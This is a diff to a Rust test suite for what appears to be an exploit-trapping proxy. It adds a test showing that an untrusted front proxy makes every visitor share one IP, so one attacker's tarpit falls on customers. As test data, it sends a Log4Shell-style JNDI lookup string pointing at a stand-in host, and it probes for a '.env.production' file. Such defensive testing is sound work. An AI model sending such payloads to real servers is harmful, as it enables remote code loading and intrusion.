@@ -1531,15 +1531,19 @@ async fn test_unread_sse_session_releases_its_permit_even_while_it_is_fed() {
     let messages = head.lines().find_map(|l| l.strip_prefix("data:")).map(str::trim).unwrap().to_owned();
 
     let client = reqwest::Client::new();
-    let big_id = "i".repeat(60_000);
-    for _ in 0..200 {
+    let (id, mut fed_bytes) = ("i".repeat(128), 0);
+    // More than the socket and the client take without reading.
+    while fed_bytes < 12 << 20 {
         let fed = client
             .post(format!("http://{addr}{messages}"))
-            .json(&json!({ "jsonrpc": "2.0", "id": big_id, "method": "ping" }))
+            .json(&json!({ "jsonrpc": "2.0", "id": id, "method": "tools/list" }))
             .send()
             .await
             .unwrap();
         assert_eq!(fed.status(), StatusCode::OK);
+        let answer = fed.bytes().await.unwrap().len();
+        assert!(answer > 1000, "{answer} bytes");
+        fed_bytes += answer;
     }
     tokio::time::sleep(Duration::from_secs(3)).await;
 
@@ -1876,4 +1880,38 @@ async fn test_http_reload_handle_swaps_policy_canaries_secrets_and_reports_resta
 
     let _ = tx.send(true);
     let _ = upstream_shutdown.send(true);
+}
+
+/// The effect that the Docker and Kubernetes instructions warn about.
+#[tokio::test]
+async fn a_proxy_missing_from_trusted_proxies_makes_all_visitors_one() {
+    let mut policy = base_policy(DeploymentMode::ForwardAuth);
+    policy.trusted_proxies = vec!["10.99.0.1/32".parse::<IpNet>().unwrap()];
+    policy.http.exploit_traps = true;
+    let mut trusted = policy.clone();
+    trusted.trusted_proxies = vec!["127.0.0.0/8".parse::<IpNet>().unwrap()];
+
+    for (policy, probe_decision, customer_decision) in [(policy, "allow", "tarpit"), (trusted, "tarpit", "allow")] {
+        let (deps, _bans) = test_deps(Vec::new(), CanaryEngine::new(test_keyring(), Vec::new()), None, None);
+        let (_main, admin, shutdown) = spawn_haldir(HttpServerConfig::new(policy), deps).await;
+        let client = reqwest::Client::new();
+        let check = async |ip: &str, uri: &str, ua: &str| {
+            let answer = client
+                .get(format!("http://{admin}/_haldir/check"))
+                .header("X-Haldir-Client-IP", ip)
+                .header("X-Forwarded-For", ip)
+                .header("X-Original-URI", uri)
+                .header("User-Agent", ua)
+                .send()
+                .await
+                .unwrap();
+            answer.headers()["x-haldir-decision"].to_str().unwrap().to_owned()
+        };
+        // Without trust `/_haldir/check` itself is judged, and the path trap is not seen.
+        assert_eq!(check("198.51.100.7", "/.env.production", "Mozilla/5.0").await, probe_decision);
+        // One attacker with a hostile User-Agent, then a customer who has nothing to do with it.
+        let _ = check("198.51.100.8", "/", "${jndi:ldap://x.example/a}").await;
+        assert_eq!(check("203.0.113.50", "/", "Mozilla/5.0").await, customer_decision);
+        let _ = shutdown.send(true);
+    }
 }
